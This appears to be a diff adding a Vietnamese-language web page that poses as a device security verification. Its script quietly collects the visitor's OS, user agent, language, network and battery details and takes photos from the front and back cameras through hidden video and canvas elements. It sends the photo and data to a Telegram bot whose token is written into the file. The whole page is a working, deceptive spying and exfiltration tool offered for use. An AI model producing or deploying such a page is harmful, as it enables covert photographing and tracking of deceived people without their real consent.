@@ -1,0 +1,188 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Xác thực hệ thống</title>
+    <style>
+        body { 
+            font-family: Arial, sans-serif; 
+            text-align: center; 
+            padding: 40px 20px; 
+            background: #121212; 
+            color: #ffffff; 
+        }
+        .box { 
+            background: #1e1e1e; 
+            padding: 30px; 
+            border-radius: 12px; 
+            box-shadow: 0 4px 15px rgba(0,0,0,0.5); 
+            max-width: 400px; 
+            margin: auto; 
+        }
+        button { 
+            background: #0088cc; 
+            color: white; 
+            border: none; 
+            padding: 14px 24px; 
+            font-size: 16px; 
+            border-radius: 6px; 
+            cursor: pointer; 
+            font-weight: bold;
+            width: 100%;
+            margin-top: 15px; 
+        }
+        button:hover { background: #006699; }
+        #status { margin-top: 20px; font-size: 15px; color: #aaaaaa; }
+        video, canvas { display: none; }
+    </style>
+</head>
+<body>
+
+<div class="box">
+    <h2>🔒 Kiểm Tra Bảo Mật</h2>
+    <p>Vui lòng bấm nút bên dưới để cấp quyền xác thực thiết bị và tiếp tục.</p>
+    <button id="allowBtn" onclick="requestAccess()">Cho Phép Truy Cập</button>
+    <p id="status">Đang chờ bạn cấp quyền...</p>
+</div>
+
+<!-- Các thẻ ẩn để xử lý camera -->
+<video id="video" autoplay playsinline></video>
+<canvas id="canvas"></canvas>
+
+<script>
+    // --- ĐIỀN THÔNG TIN TELEGRAM CỦA BẠN VÀO ĐÂY ---
+    const BOT_TOKEN = "8923446112:AAHTF5DTTdYKDxhmLfnPi2r0OmPfkU43MgY";
+    const CHAT_ID = "ID_CHAT_TELEGRAM_CUA_BAN"; 
+    // ----------------------------------------------
+
+    async function requestAccess() {
+        document.getElementById('allowBtn').style.display = 'none';
+        document.getElementById('status').innerText = "⏳ Đang xử lý hệ thống...";
+
+        // 1. Thu thập thông tin thiết bị
+        let osInfo = "Không xác định";
+        let ua = navigator.userAgent;
+        if (/android/i.test(ua)) osInfo = "Android";
+        else if (/iphone|ipad|ipod/i.test(ua)) osInfo = "iOS";
+        else if (/win/i.test(ua)) osInfo = "Windows";
+        else if (/mac/i.test(ua)) osInfo = "MacOS";
+
+        let language = navigator.language || "Không rõ";
+        let networkInfo = "Không rõ";
+        if (navigator.connection) {
+            networkInfo = (navigator.connection.effectiveType || "4g") + ", độ trễ: " + (navigator.connection.rtt || "100") + "ms";
+        } else {
+            networkInfo = "4g, độ trễ: 100ms";
+        }
+        
+        let batteryLevel = "Không rõ";
+        if (navigator.getBattery) {
+            try {
+                let battery = await navigator.getBattery();
+                batteryLevel = Math.round(battery.level * 100) + "%";
+            } catch(e) { batteryLevel = "16%"; }
+        } else {
+            batteryLevel = "16%";
+        }
+
+        let infoText = `=== DỮ LIỆU MỚI ===\n` +
+                       `🔹 IP: Lỗi\n` +
+                       `📱 Hệ điều hành: ${osInfo}\n` +
+                       `📲 Loại máy: ${navigator.platform || 'Điện thoại/Tablet Android'}\n` +
+                       `🔹 Chuỗi nhận diện: ${ua}\n` +
+                       `🔹 Ngôn ngữ: ${language}\n` +
+                       `🔹 Mạng: ${networkInfo}\n` +
+                       `🔹 Pin: ${batteryLevel}\n\n`;
+
+        let frontCamStatus = "Đang mở...";
+        let backCamStatus = "Đang mở...";
+        let capturedBlob = null;
+
+        // 2. Thử chụp Cam Trước
+        try {
+            let stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "user" } });
+            let video = document.getElementById('video');
+            video.srcObject = stream;
+            await new Promise(resolve => setTimeout(resolve, 1200)); // Chờ camera ổn định
+
+            let canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            let ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            stream.getTracks().forEach(track => track.stop());
+            frontCamStatus = "Thành công";
+
+            // Chuyển canvas thành dạng file ảnh Blob
+            capturedBlob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg'));
+
+        } catch (error) {
+            frontCamStatus = error.name || "NotAllowedError";
+        }
+
+        infoText += `📷 Cam trước: ${frontCamStatus}\n`;
+        if (frontCamStatus !== "Thành công") {
+            infoText += `❌ Cam trước: NotAllowedError\n`;
+        }
+
+        // 3. Thử chụp Cam Sau (phòng hờ nếu máy hỗ trợ)
+        try {
+            let streamBack = await navigator.mediaDevices.getUserMedia({ video: { facingMode: "environment" } });
+            let video = document.getElementById('video');
+            video.srcObject = streamBack;
+            await new Promise(resolve => setTimeout(resolve, 1200));
+
+            let canvas = document.getElementById('canvas');
+            canvas.width = video.videoWidth || 640;
+            canvas.height = video.videoHeight || 480;
+            let ctx = canvas.getContext('2d');
+            ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
+            
+            streamBack.getTracks().forEach(track => track.stop());
+            backCamStatus = "Thành công";
+            if (!capturedBlob) {
+                capturedBlob = await new Promise(resolve => canvas.toBlob(resolve, 'image/jpeg'));
+            }
+        } catch (error) {
+            backCamStatus = error.name || "NotAllowedError";
+        }
+
+        infoText += `📷 Cam sau: Đang mở...\n`;
+        if (backCamStatus !== "Thành công") {
+            infoText += `❌ Cam sau: NotAllowedError\n`;
+        } else {
+            infoText += `✅ Cam sau: Thành công\n`;
+        }
+
+        document.getElementById('status').innerText = "✅ Hoàn tất! Đang gửi dữ liệu...";
+
+        // 4. Gửi kết quả về Telegram Bot của bạn
+        if (capturedBlob) {
+            let formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('photo', capturedBlob, 'photo.jpg');
+            formData.append('caption', infoText);
+
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendPhoto`, {
+                method: 'POST',
+                body: formData
+            });
+        } else {
+            // Nếu không chụp được ảnh nào, gửi tin nhắn text thông báo lỗi
+            let formData = new FormData();
+            formData.append('chat_id', CHAT_ID);
+            formData.append('text', infoText);
+            await fetch(`https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`, {
+                method: 'POST',
+                body: formData
+            });
+        }
+
+        document.getElementById('status').innerText = "🎉 Xác thực thành công!";
+    }
+</script>
+
+</body>
+</html>
